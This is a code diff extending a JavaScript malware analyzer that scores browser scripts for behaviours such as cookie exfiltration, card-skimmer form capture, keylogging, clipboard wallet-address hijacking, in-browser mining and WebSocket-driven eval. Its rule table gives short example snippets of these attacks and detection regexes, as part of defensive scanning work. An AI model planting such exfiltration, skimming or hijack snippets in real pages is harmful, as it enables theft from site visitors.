@@ -1,28 +1,43 @@
 import { ancestor } from 'acorn-walk';
+import { collectFlows } from './flow.js';
 
-// The critical chain requires a sink lexically in the
-// callback of a WebSocket message listener; it does not follow aliases.
-const name = (node) => node?.type === 'Identifier' ? node.name : undefined;
-const property = (node) => node?.type === 'MemberExpression'
-  ? (node.computed ? node.property?.value : name(node.property)) : undefined;
-const isCall = (node, target) => node?.type === 'CallExpression' && name(node.callee) === target;
-const isNew = (node, target) => node?.type === 'NewExpression' && name(node.callee) === target;
-const literal = (node, value) => node?.type === 'Literal' && node.value === value;
-const globalObject = (node) => ['window', 'globalThis'].includes(name(node));
-const browserObject = (node, target) => name(node) === target ||
-  (property(node) === target && globalObject(node.object));
-const documentObject = (node) => browserObject(node, 'document');
-const scriptCreation = (node) => node?.type === 'CallExpression' &&
-  property(node.callee) === 'createElement' && documentObject(node.callee.object) && literal(node.arguments[0], 'script');
-const DETAILS = {
-  'dynamic-code-execution': ['high', 'Dynamic code execution', 'Review code passed to a JavaScript execution sink.'],
-  websocket: ['medium', 'WebSocket connection', 'Review the WebSocket endpoint and incoming messages.'],
-  'network-request': ['medium', 'Network request', 'Review network destinations and transmitted data.'],
-  'sensitive-browser-data': ['medium', 'Browser data access', 'Review access to cookies or browser storage.'],
-  'script-injection': ['high', 'Dynamic script source', 'Review the source assigned to a script element.'],
-  obfuscation: ['low', 'Obfuscated content', 'Review encoded or reconstructed strings.'],
-  'remote-code-execution-chain': ['critical', 'Remote code execution chain', 'A WebSocket message callback directly invokes a code execution sink.'],
+// Every rule the analyzer can report. `points` feed the score; the page and the README are generated from this.
+export const RULES = {
+  'remote-code-execution-chain': { severity: 'critical', points: 70, category: 'Execution', title: 'Remote code execution chain', description: 'A WebSocket message callback directly invokes a code execution sink.', example: 'socket.onmessage = (e) => eval(e.data)' },
+  'dynamic-code-execution': { severity: 'high', points: 25, category: 'Execution', title: 'Dynamic code execution', description: 'Review code passed to a JavaScript execution sink.', example: 'eval(x) · new Function(x) · (0, eval)(x) · window["ev" + "al"](x)' },
+  'script-injection': { severity: 'high', points: 15, category: 'Execution', title: 'Dynamic script source', description: 'Review the source assigned to a script element.', example: 'script.src = computedUrl' },
+  'dom-injection': { severity: 'high', points: 20, category: 'Execution', title: 'Markup that runs code', description: 'Markup written into the page contains a script, a frame or an inline event handler.', example: 'document.write("<script src=…>")' },
+  'remote-import': { severity: 'high', points: 20, category: 'Execution', title: 'Remote dynamic import', description: 'A module is imported at run time from an absolute, data: or blob: URL.', example: 'import("https://…/x.js")' },
+  'blob-code-execution': { severity: 'high', points: 20, category: 'Execution', title: 'Code run from a blob or data URL', description: 'A worker, import or script is started from a URL built in memory.', example: 'new Worker(URL.createObjectURL(new Blob([code])))' },
+  'data-exfiltration': { severity: 'high', points: 40, category: 'Data theft', title: 'Sensitive data sent out', description: 'Cookies, storage, form values, keystrokes or clipboard contents flow into a network request, beacon or redirect.', example: 'fetch("https://…", { body: document.cookie })' },
+  'form-capture': { severity: 'medium', points: 15, category: 'Data theft', title: 'Form field capture', description: 'Form field values are collected and sent to another origin, the shape of a card skimmer.', example: 'new Image().src = "https://…?d=" + btoa(input.value)' },
+  'keystroke-capture': { severity: 'medium', points: 15, category: 'Data theft', title: 'Keystroke capture', description: 'Key presses are recorded and sent over the network.', example: 'onkeydown → sendBeacon(url, e.key)' },
+  'clipboard-access': { severity: 'medium', points: 10, category: 'Data theft', title: 'Clipboard read', description: 'The script reads what the visitor has copied.', example: 'navigator.clipboard.readText()' },
+  'clipboard-hijack': { severity: 'high', points: 30, category: 'Data theft', title: 'Clipboard replacement', description: 'Copied text is replaced with a wallet address, or matched against address patterns before being rewritten.', example: 'oncopy → clipboardData.setData("text/plain", "0x…")' },
+  'sensitive-browser-data': { severity: 'medium', points: 15, category: 'Data theft', title: 'Browser data access', description: 'Review access to cookies or browser storage.', example: 'document.cookie · localStorage' },
+  websocket: { severity: 'medium', points: 15, category: 'Network', title: 'WebSocket connection', description: 'Review the WebSocket endpoint and incoming messages.', example: 'new WebSocket("wss://…")' },
+  'network-request': { severity: 'medium', points: 10, category: 'Network', title: 'Network request', description: 'Review network destinations and transmitted data.', example: 'fetch · XMLHttpRequest · sendBeacon' },
+  redirect: { severity: 'medium', points: 10, category: 'Network', title: 'Scripted redirect', description: 'The page is sent to a destination that is assembled at run time or carries visitor data.', example: 'location.href = "https://…/" + document.cookie' },
+  'wallet-interaction': { severity: 'medium', points: 15, category: 'Abuse', title: 'Wallet transaction request', description: 'The script asks a crypto wallet to sign, send or approve. Review what is being authorised.', example: 'ethereum.request({ method: "eth_sendTransaction" })' },
+  'crypto-mining': { severity: 'high', points: 40, category: 'Abuse', title: 'Cryptocurrency miner', description: 'Names or endpoints of a known in-browser miner are present.', example: 'new CoinHive.Anonymous(key).start()' },
+  'anti-debugging': { severity: 'medium', points: 15, category: 'Evasion', title: 'Anti-debugging', description: 'The script traps or detects developer tools.', example: 'setInterval(() => { debugger }, 100)' },
+  fingerprinting: { severity: 'low', points: 5, category: 'Evasion', title: 'Device fingerprinting', description: 'Several device and browser traits are collected together.', example: 'userAgent + hardwareConcurrency + canvas.toDataURL()' },
+  obfuscation: { severity: 'low', points: 10, category: 'Evasion', title: 'Obfuscated content', description: 'Review encoded or reconstructed strings.', example: 'atob("…") · String.fromCharCode(…) · "\\x65\\x76"' },
+  'opaque-code': { severity: 'medium', points: 30, category: 'Evasion', title: 'Obfuscated beyond static reach', description: 'The code hides its names and strings in ways this analyzer could not resolve, so missing findings do not mean it is safe.', example: 'var _0xa1 = _0xb2(0x1f); _0xd4[_0xa1](…)' },
 };
+
+const MAX_OCCURRENCES = 50;
+const MARKUP_THAT_RUNS = /<\s*script\b|<\s*iframe\b|javascript:|\bon[a-z]{3,}\s*=/i;
+const WALLET_METHODS = new Set(['eth_sendTransaction', 'eth_sign', 'personal_sign', 'eth_signTypedData', 'eth_signTypedData_v3', 'eth_signTypedData_v4', 'setApprovalForAll', 'signAndSendTransaction', 'signAllTransactions']);
+const MINER = /coin-?hive|cryptonight|crypto-?loot|jsecoin|webminepool|deepminer|coinimp|stratum\+tcp/i;
+const WALLET_ADDRESS = /\b0x[a-fA-F0-9]{40}\b|\bbc1[a-z0-9]{25,59}\b|\b[13][a-km-zA-HJ-NP-Z1-9]{25,34}\b/;
+const ADDRESS_PATTERN = /\[a-fA-F0-9\]\{40\}|\[0-9a-fA-F\]\{40\}|\[13\]\[a-km-z|bc1\[/;
+const FINGERPRINT_NAVIGATOR = new Set(['userAgent', 'hardwareConcurrency', 'deviceMemory', 'plugins', 'languages', 'platform', 'maxTouchPoints', 'webdriver']);
+const FINGERPRINT_SCREEN = new Set(['width', 'height', 'colorDepth', 'pixelDepth', 'availWidth', 'availHeight']);
+
+const name = (node) => (node?.type === 'Identifier' ? node.name : undefined);
+const literal = (node, value) => node?.type === 'Literal' && node.value === value;
+const isFunction = (node) => ['FunctionExpression', 'ArrowFunctionExpression', 'FunctionDeclaration'].includes(node?.type);
 const entropy = (value) => {
   const counts = new Map();
   for (const char of value) counts.set(char, (counts.get(char) ?? 0) + 1);
@@ -32,41 +47,110 @@ const entropy = (value) => {
   }, 0);
 };
 
-function dynamicSink(node) {
-  if (isCall(node, 'eval') || isCall(node, 'Function') || isNew(node, 'Function')) return true;
-  if (!isCall(node, 'setTimeout') && !isCall(node, 'setInterval')) return false;
-  const code = node.arguments[0];
-  return (code?.type === 'Literal' && typeof code.value === 'string') || code?.type === 'TemplateLiteral';
-}
-
-function directSink(callback) {
-  if (!callback || !['FunctionExpression', 'ArrowFunctionExpression'].includes(callback.type)) return false;
-  let found = false;
-  const visit = (node) => {
-    if (!node || found) return;
-    if (node !== callback && ['FunctionExpression', 'ArrowFunctionExpression', 'FunctionDeclaration'].includes(node.type)) return;
-    if (dynamicSink(node)) found = true;
-    for (const [key, value] of Object.entries(node)) {
-      if (key === 'loc' || key === 'range' || key === 'start' || key === 'end') continue;
-      if (Array.isArray(value)) value.forEach((child) => child?.type && visit(child));
-      else if (value?.type) visit(value);
+/** Shared syntax helpers bound to one evaluator, so computed and folded names read like plain ones. */
+export function createHelpers(evaluator) {
+  const property = (node) => (node?.type !== 'MemberExpression' ? undefined
+    : node.computed ? (typeof node.property?.value === 'string' ? node.property.value : evaluator.string(node.property)) : name(node.property));
+  const globalObject = (node) => ['window', 'globalThis', 'self', 'top', 'parent'].includes(name(node));
+  const browserObject = (node, target) => name(node) === target || (property(node) === target && globalObject(node.object));
+  const isCall = (node, target) => node?.type === 'CallExpression' && name(node.callee) === target;
+  const isNew = (node, target) => node?.type === 'NewExpression' &&
+    (name(node.callee) === target || (property(node.callee) === target && globalObject(node.callee.object)));
+  // String pieces that are visible in an expression: literals, template text and anything that folds.
+  const stringPieces = (node, out = []) => {
+    if (!node || typeof node.type !== 'string' || isFunction(node)) return out;
+    const folded = evaluator.string(node);
+    if (folded !== undefined) { out.push(folded); return out; }
+    if (node.type === 'TemplateLiteral') for (const quasi of node.quasis) out.push(quasi.value.cooked ?? '');
+    for (const [key, child] of Object.entries(node)) {
+      if (key === 'loc' || key === 'type') continue;
+      if (Array.isArray(child)) for (const item of child) stringPieces(item, out);
+      else if (child && typeof child.type === 'string') stringPieces(child, out);
     }
+    return out;
   };
-  visit(callback.body);
-  return found;
+  /** The constant text an expression starts with: "https://x/?d=" for "https://x/?d=" + value. */
+  const prefix = (node) => {
+    const folded = evaluator.string(node);
+    if (folded !== undefined) return folded;
+    if (node?.type === 'BinaryExpression' && node.operator === '+') return prefix(node.left);
+    if (node?.type === 'TemplateLiteral') return node.quasis[0].value.cooked ?? undefined;
+    return undefined;
+  };
+  return { property, globalObject, browserObject, isCall, isNew, stringPieces, prefix };
 }
 
-export function collectFindings(ast) {
+export function collectFindings(ast, source, evaluator, locate) {
+  const helpers = createHelpers(evaluator);
+  const { property, globalObject, browserObject, isCall, isNew, stringPieces } = helpers;
   const found = new Map();
+  const layers = [];
+  const stats = { calls: 0, opaqueCalls: 0, identifiers: new Set(), hexIdentifiers: new Set() };
   const bindings = new WeakMap();
   const assignments = [];
   const firstReassignment = new WeakMap();
-  const add = (id, node) => {
+  const fingerprints = new Map();
+  let clipboardWrite;
+  let addressPattern = false;
+
+  const add = (id, node, detail) => {
+    const place = locate(node);
+    const snippet = source.slice(node.start, node.end).replace(/\s+/g, ' ').slice(0, 160);
+    const occurrence = { ...place, snippet, ...(detail ? { detail } : {}) };
     if (!found.has(id)) {
-      const [severity, title, description] = DETAILS[id];
-      found.set(id, { id, severity, title, description, location: { line: node.loc.start.line, column: node.loc.start.column } });
+      const { severity, title, description } = RULES[id];
+      found.set(id, { id, severity, title, description, location: { line: place.line, column: place.column }, evidence: { snippet, occurrences: [] } });
     }
+    const { occurrences } = found.get(id).evidence;
+    if (occurrences.some((item) => item.start === occurrence.start && item.end === occurrence.end && item.snippet === snippet)) return;
+    if (occurrences.length < MAX_OCCURRENCES) occurrences.push(occurrence);
   };
+
+  const documentObject = (node) => browserObject(node, 'document');
+  const scriptCreation = (node) => node?.type === 'CallExpression' &&
+    property(node.callee) === 'createElement' && documentObject(node.callee.object) &&
+    (literal(node.arguments[0], 'script') || evaluator.string(node.arguments[0]) === 'script');
+  const nativeCallee = (node) => name(node) ?? undefined;
+  const sinkName = (callee) => {
+    const direct = nativeCallee(callee);
+    const resolved = evaluator.nativeName(callee);
+    if (resolved) return resolved;
+    return ['eval', 'Function', 'setTimeout', 'setInterval'].includes(direct) ? direct : undefined;
+  };
+
+  /** Which execution sink a call is, with the code it runs when that code is readable. */
+  function sinkOf(node) {
+    if (node?.type !== 'CallExpression' && node?.type !== 'NewExpression') return undefined;
+    const target = sinkName(node.callee);
+    if (target === 'eval' && node.type === 'CallExpression') return { via: 'eval', code: evaluator.string(node.arguments[0]) };
+    if (target === 'Function') return { via: 'Function', code: node.arguments.length ? evaluator.string(node.arguments.at(-1)) : undefined };
+    if ((target === 'setTimeout' || target === 'setInterval') && node.type === 'CallExpression') {
+      const code = node.arguments[0];
+      const text = evaluator.string(code);
+      if ((code?.type === 'Literal' && typeof code.value === 'string') || code?.type === 'TemplateLiteral' || text !== undefined) return { via: target, code: text };
+    }
+    return undefined;
+  }
+  const dynamicSink = (node) => Boolean(sinkOf(node));
+
+  function directSink(callback) {
+    if (!isFunction(callback)) return false;
+    let hit = false;
+    const visit = (node) => {
+      if (!node || hit) return;
+      if (node !== callback && isFunction(node)) return;
+      if (dynamicSink(node)) hit = true;
+      for (const [key, value] of Object.entries(node)) {
+        if (key === 'loc' || key === 'range' || key === 'start' || key === 'end') continue;
+        if (Array.isArray(value)) value.forEach((child) => child?.type && visit(child));
+        else if (value?.type) visit(value);
+      }
+    };
+    visit(callback.body);
+    return hit;
+  }
+  const handler = (node) => (isFunction(node) ? node : evaluator.functionNode(node));
+
   const isScope = (node) => ['Program', 'BlockStatement', 'FunctionDeclaration', 'FunctionExpression', 'ArrowFunctionExpression'].includes(node.type);
   const isExecutionScope = (node) => ['Program', 'FunctionDeclaration', 'FunctionExpression', 'ArrowFunctionExpression'].includes(node.type);
   const bind = (scope, identifier, value) => {
@@ -75,33 +159,37 @@ export function collectFindings(ast) {
     bindings.get(scope).set(identifier.name, { value, start: identifier.start });
   };
   const scopeOf = (ancestors, blockScoped) => [...ancestors].reverse().find((node) =>
-    blockScoped ? isScope(node) : isExecutionScope(node));
+    (blockScoped ? isScope(node) : isExecutionScope(node)));
   const resolveBinding = (identifier, ancestors) => {
     for (const scope of [...ancestors].reverse().filter(isScope)) {
       const values = bindings.get(scope);
       if (values?.has(identifier)) return { scope, binding: values.get(identifier) };
     }
+    return undefined;
   };
-  const websocketReceiver = (node, ancestors) => {
-    if (isNew(node, 'WebSocket')) return true;
+  const boundAs = (kind) => (node, ancestors) => {
     const identifier = name(node);
     if (!identifier) return false;
     const resolved = resolveBinding(identifier, ancestors);
-    if (!resolved?.binding.value) return false;
-    const changesByExecutionScope = firstReassignment.get(resolved.scope)?.get(identifier);
-    return !!resolved.binding.value.websocket && !ancestors.filter(isExecutionScope).some((scope) =>
-      (changesByExecutionScope?.get(scope) ?? Infinity) < node.start);
-  };
-  const scriptReceiver = (node, ancestors) => {
-    if (scriptCreation(node)) return true;
-    const identifier = name(node);
-    if (!identifier) return false;
-    const resolved = resolveBinding(identifier, ancestors);
-    if (!resolved?.binding.value?.script) return false;
+    if (!resolved?.binding.value?.[kind]) return false;
     const changes = firstReassignment.get(resolved.scope)?.get(identifier);
-    return !ancestors.filter(isExecutionScope).some((scope) =>
-      (changes?.get(scope) ?? Infinity) < node.start);
+    return !ancestors.filter(isExecutionScope).some((scope) => (changes?.get(scope) ?? Infinity) < node.start);
   };
+  const boundSocket = boundAs('websocket');
+  const boundScript = boundAs('script');
+  const websocketReceiver = (node, ancestors) => isNew(node, 'WebSocket') || boundSocket(node, ancestors);
+  const scriptReceiver = (node, ancestors) => scriptCreation(node) || boundScript(node, ancestors);
+
+  const blobUrl = (node, depth = 0) => {
+    if (!node || depth > 3) return false;
+    const folded = evaluator.string(node);
+    if (folded !== undefined) return /^(blob:|data:(text|application)\/(javascript|ecmascript))/i.test(folded.trim());
+    if (node.type === 'CallExpression' && property(node.callee) === 'createObjectURL') return true;
+    if (node.type === 'Identifier') return blobUrl(evaluator.definitionOf(node.name), depth + 1);
+    return false;
+  };
+  const markup = (node) => MARKUP_THAT_RUNS.test(stringPieces(node).join(''));
+  const fingerprint = (key, node) => { if (!fingerprints.has(key)) fingerprints.set(key, node); };
 
   ancestor(ast, {
     VariableDeclarator(node, _state, ancestors) {
@@ -129,37 +217,90 @@ export function collectFindings(ast) {
     byExecutionScope.set(executionScope, Math.min(byExecutionScope.get(executionScope) ?? Infinity, assignment.start));
   }
 
+  const recordSink = (node) => {
+    const sink = sinkOf(node);
+    if (!sink) return;
+    add('dynamic-code-execution', node);
+    if (sink.code !== undefined && sink.code.trim()) layers.push({ via: sink.via, code: sink.code, node });
+    if (sink.code !== undefined && /\bdebugger\b/.test(sink.code)) add('anti-debugging', node);
+  };
+
   ancestor(ast, {
+    Identifier(node) {
+      stats.identifiers.add(node.name);
+      if (/^_0x[0-9a-f]{2,}$/i.test(node.name)) stats.hexIdentifiers.add(node.name);
+      if (MINER.test(node.name)) add('crypto-mining', node);
+    },
     NewExpression(node) {
       if (isNew(node, 'WebSocket')) add('websocket', node);
       if (isNew(node, 'XMLHttpRequest')) add('network-request', node);
-      if (isNew(node, 'Function')) add('dynamic-code-execution', node);
+      recordSink(node);
+      if ((isNew(node, 'Worker') || isNew(node, 'SharedWorker')) && blobUrl(node.arguments[0])) add('blob-code-execution', node);
+      if (isNew(node, 'AudioContext') || isNew(node, 'OfflineAudioContext')) fingerprint('audio', node);
+    },
+    ImportExpression(node) {
+      const target = evaluator.string(node.source);
+      if (blobUrl(node.source)) add('blob-code-execution', node);
+      else if (target !== undefined && /^(https?:)?\/\//i.test(target.trim())) add('remote-import', node);
+    },
+    DebuggerStatement(node, _state, ancestors) {
+      const repeated = ancestors.some((parent, index) => ['WhileStatement', 'DoWhileStatement', 'ForStatement'].includes(parent.type) ||
+        (isFunction(parent) && ['setInterval', 'setTimeout'].includes(sinkName(ancestors[index - 1]?.callee ?? {})) && ancestors[index - 1].arguments?.[0] === parent));
+      if (repeated) add('anti-debugging', node);
+    },
+    BinaryExpression(node) {
+      if (node.operator !== '-') return;
+      const pair = [property(node.left), property(node.right)].sort().join(',');
+      if (pair === 'innerWidth,outerWidth' || pair === 'innerHeight,outerHeight') add('anti-debugging', node);
     },
     CallExpression(node, _state, ancestors) {
-      if (dynamicSink(node)) add('dynamic-code-execution', node);
-      if (isCall(node, 'fetch') ||
-          (property(node.callee) === 'fetch' && globalObject(node.callee.object)) ||
-          (property(node.callee) === 'sendBeacon' && browserObject(node.callee.object, 'navigator'))) {
+      stats.calls++;
+      const callee = node.callee;
+      const method = property(callee);
+      if (callee.type === 'MemberExpression' && callee.computed && method === undefined &&
+          !(callee.property.type === 'Literal' && typeof callee.property.value === 'number')) stats.opaqueCalls++;
+      recordSink(node);
+      if (isCall(node, 'fetch') || (method === 'fetch' && globalObject(callee.object)) || evaluator.nativeName(callee) === 'fetch' ||
+          (method === 'sendBeacon' && browserObject(callee.object, 'navigator'))) {
         add('network-request', node);
       }
-      if (isCall(node, 'atob') || (property(node.callee) === 'fromCharCode' && browserObject(node.callee.object, 'String') &&
+      if (isCall(node, 'atob') || (method === 'fromCharCode' && browserObject(callee.object, 'String') &&
           node.arguments.length >= 3 && node.arguments.every((arg) => arg.type === 'Literal' && Number.isInteger(arg.value)))) {
         add('obfuscation', node);
       }
-      if (property(node.callee) === 'addEventListener' && literal(node.arguments[0], 'message') &&
-          websocketReceiver(node.callee.object, ancestors) && directSink(node.arguments[1])) {
+      if (callee.type === 'FunctionExpression' && /^p,a,c,k,e,[dr]$/.test(callee.params.map(name).join(','))) add('obfuscation', node);
+      if (method === 'addEventListener' && websocketReceiver(callee.object, ancestors) &&
+          (literal(node.arguments[0], 'message') || evaluator.string(node.arguments[0]) === 'message') && directSink(handler(node.arguments[1]))) {
         add('remote-code-execution-chain', node);
       }
+      if ((method === 'write' || method === 'writeln') && documentObject(callee.object) && node.arguments.some(markup)) add('dom-injection', node);
+      if (method === 'insertAdjacentHTML' && markup(node.arguments[1])) add('dom-injection', node);
+      if (isCall(node, 'importScripts') && node.arguments.some((arg) => blobUrl(arg))) add('blob-code-execution', node);
+      if ((method === 'readText' || method === 'read') && property(callee.object) === 'clipboard') add('clipboard-access', node);
+      if (method === 'getData' && property(callee.object) === 'clipboardData') add('clipboard-access', node);
+      if ((method === 'writeText' && property(callee.object) === 'clipboard') || (method === 'setData' && property(callee.object) === 'clipboardData')) {
+        clipboardWrite ??= node;
+        if (WALLET_ADDRESS.test(stringPieces(node.arguments.at(-1)).join(' '))) add('clipboard-hijack', node);
+      }
+      if (WALLET_METHODS.has(method)) add('wallet-interaction', node);
+      if (method === 'toDataURL' || method === 'getImageData') fingerprint('canvas', node);
+      if (method === 'getTimezoneOffset' || method === 'resolvedOptions') fingerprint('timezone', node);
     },
     MemberExpression(node) {
-      if ((documentObject(node.object) && property(node) === 'cookie') ||
-          ['localStorage', 'sessionStorage'].some((target) =>
-            browserObject(node, target) || browserObject(node.object, target))) {
+      const key = property(node);
+      if ((documentObject(node.object) && key === 'cookie') ||
+          ['localStorage', 'sessionStorage'].some((target) => browserObject(node, target) || browserObject(node.object, target))) {
         add('sensitive-browser-data', node);
       }
+      if (browserObject(node.object, 'navigator') && FINGERPRINT_NAVIGATOR.has(key)) fingerprint(`navigator.${key}`, node);
+      if (browserObject(node.object, 'screen') && FINGERPRINT_SCREEN.has(key)) fingerprint(`screen.${key}`, node);
     },
     Literal(node) {
+      if (node.regex) { if (ADDRESS_PATTERN.test(node.regex.pattern)) addressPattern = true; return; }
       if (typeof node.value !== 'string') return;
+      if (WALLET_METHODS.has(node.value) && (node.value.startsWith('eth_') || node.value === 'personal_sign')) add('wallet-interaction', node);
+      if (MINER.test(node.value)) add('crypto-mining', node);
+      if (node.value === 'WEBGL_debug_renderer_info') fingerprint('webgl', node);
       const escapes = node.raw.match(/\\(?:x[0-9a-fA-F]{2}|u[0-9a-fA-F]{4})/g) ?? [];
       if (escapes.length >= 4 && escapes.join('').length / node.raw.length >= 0.5) add('obfuscation', node);
       const value = node.value;
@@ -168,14 +309,23 @@ export function collectFindings(ast) {
           entropy(value.replace(/=+$/, '')) >= 4.2) add('obfuscation', node);
     },
     AssignmentExpression(node, _state, ancestors) {
-      if (property(node.left) === 'onmessage' && websocketReceiver(node.left.object, ancestors) && directSink(node.right)) {
+      const key = property(node.left);
+      if (key === 'onmessage' && websocketReceiver(node.left.object, ancestors) && directSink(handler(node.right))) {
         add('remote-code-execution-chain', node);
       }
-      if (property(node.left) === 'src' && scriptReceiver(node.left.object, ancestors) &&
-          node.right.type !== 'Literal') {
-        add('script-injection', node);
+      if (key === 'src' && scriptReceiver(node.left.object, ancestors) && node.right.type !== 'Literal') {
+        add(blobUrl(node.right) ? 'blob-code-execution' : 'script-injection', node);
       }
+      if ((key === 'innerHTML' || key === 'outerHTML' || key === 'srcdoc') && markup(node.right)) add('dom-injection', node);
     },
   });
-  return [...found.values()].sort((a, b) => a.location.line - b.location.line || a.location.column - b.location.column);
+
+  if (evaluator.hasStringArray) add('obfuscation', evaluator.plumbing[0] ?? ast);
+  if (clipboardWrite && addressPattern) add('clipboard-hijack', clipboardWrite);
+  if (fingerprints.size >= 4) for (const node of fingerprints.values()) add('fingerprinting', node);
+
+  for (const flow of collectFlows(ast, evaluator, helpers)) add(flow.id, flow.node, flow.detail);
+
+  const findings = [...found.values()];
+  return { findings, layers, stats: { calls: stats.calls, opaqueCalls: stats.opaqueCalls, identifiers: stats.identifiers.size, hexIdentifiers: stats.hexIdentifiers.size } };
 }
